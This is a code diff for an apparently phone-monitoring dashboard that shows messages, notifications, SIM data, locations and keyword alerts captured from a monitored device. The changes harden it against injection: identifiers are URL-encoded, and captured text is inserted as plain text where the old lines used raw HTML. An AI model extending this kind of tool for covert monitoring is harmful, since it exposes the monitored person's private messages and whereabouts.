-  msg: { svg:'<svg viewBox="0 0 24 24" fill="#fff"><path d="M12 2C6.5 2 2 6.1 2 11.2c0 2.9 1.5 5.5 3.8 7.2v3.5l3.5-1.9c.9.2 1.8.4 2.7.4 5.5 0 10-4.1 10-9.2S17.5 2 12 2zm1.1 12.4l-2.5-2.7-5 2.7 5.5-5.8 2.6 2.7 4.9-2.7-5.5 5.8z"/></svg>', hex:'#00B2FF' },
+  msg: { svg:'<svg viewBox="0 0 24 24" fill="#fff"><path d="M12 2C6.5 2 2 6.1 2 11.2c0 2.9 1.5 5.5 3.8 7.2v3.5l3.5-1.9c.9.2 1.8.4 2.7.4 5.5 0 10-4.1 10-9.2S17.5 2 12 2z"/></svg>', hex:'#00B2FF' },
 };
 
 async function loadSocial(deviceId, pkg, label, logoKey){
   try {
-    const msgs = await api(`/api/devices/${deviceId}/messages`).catch(() => []);
-    const notifs = await api(`/api/devices/${deviceId}/notifications`).catch(() => []);
+    const msgs = await api(`/api/devices/${encodeURIComponent(deviceId)}/messages`).catch(() => []);
+    const notifs = await api(`/api/devices/${encodeURIComponent(deviceId)}/notifications`).catch(() => []);
     const data = [...(Array.isArray(msgs) ? msgs : []), ...(Array.isArray(notifs) ? notifs : [])];
     const filtered = data.filter(x => {
       const appStr = String(x.package || x.app || x.pkg || '').toLowerCase();
@@ -1439,7 +1620,9 @@ async function loadSocial(deviceId, pkg, label, logoKey){
       const preview = m.body || m.text || m.summary || '';
       const row = document.createElement('div'); row.className = 'contact-row';
       row.innerHTML = `<div class="contact-avatar">${sender.slice(0,1).toUpperCase()}</div>
-        <div class="contact-info"><div class="n">${sender}</div><div class="p">${preview.slice(0,80)}</div></div>`;
+        <div class="contact-info"><div class="n"></div><div class="p"></div></div>`;
+      row.querySelector('.n').textContent = sender;
+      row.querySelector('.p').textContent = preview.slice(0, 80);
       body.appendChild(row);
     });
   } catch(e){ $('subBody').innerHTML = emptyState('No ' + label + ' Data Yet', 'Data is captured when ' + label + ' is used on the device.'); }
@@ -1448,7 +1631,7 @@ async function loadSocial(deviceId, pkg, label, logoKey){
 /* ─── SIM ───────────────────────────────────────────────── */
 async function loadSim(deviceId){
   try {
-    const d = await api(`/api/devices/${deviceId}/sim`);
+    const d = await api(`/api/devices/${encodeURIComponent(deviceId)}/sim`);
     $('subBody').innerHTML = `
       <div class="sim-card">
         <div class="sim-icon" style="background:#122344">
@@ -1474,7 +1657,7 @@ async function loadSim(deviceId){
 /* ─── GEO / KEYWORDS ────────────────────────────────────── */
 async function loadGeo(deviceId){
   try {
-    const data = await api(`/api/devices/${deviceId}/locations`);
+    const data = await api(`/api/devices/${encodeURIComponent(deviceId)}/locations`);
     const body = $('subBody'); body.innerHTML = '';
     if(!data || data.length === 0){ body.innerHTML = emptyState('Geofencing Alerts', 'No geofencing alerts'); return; }
     data.slice(0, 50).forEach(l => {
@@ -1490,12 +1673,13 @@ async function loadGeo(deviceId){
 async function loadKeywords(deviceId){
   $('subBody').innerHTML = `
     <div class="search"><input placeholder="Add keyword..." id="kwInput"></div>
-    <div style="padding:0 12px 12px"><button style="width:100%;padding:13px;border-radius:10px;background:#2f7cff;color:#fff;font-weight:600" onclick="addKeyword('${deviceId}')">Add</button></div>
+    <div style="padding:0 12px 12px"><button type="button" id="addKwBtn" style="width:100%;padding:13px;border-radius:10px;background:#2f7cff;color:#fff;font-weight:600">Add</button></div>
     <div class="empty"><svg viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg><h3>No keyword matches yet</h3><p>Add keywords to be alerted when they appear.</p></div>`;
+  $('addKwBtn').onclick = () => addKeyword(deviceId);
 }
 function addKeyword(deviceId){
   const kw = $('kwInput')?.value?.trim(); if(!kw) return;
-  sendCommand(deviceId, 'add_keyword', {keyword: kw});
+  sendCommand(deviceId, 'add_keyword', { keyword: kw });
   toast('Keyword added: ' + kw);
   $('kwInput').value = '';
 }
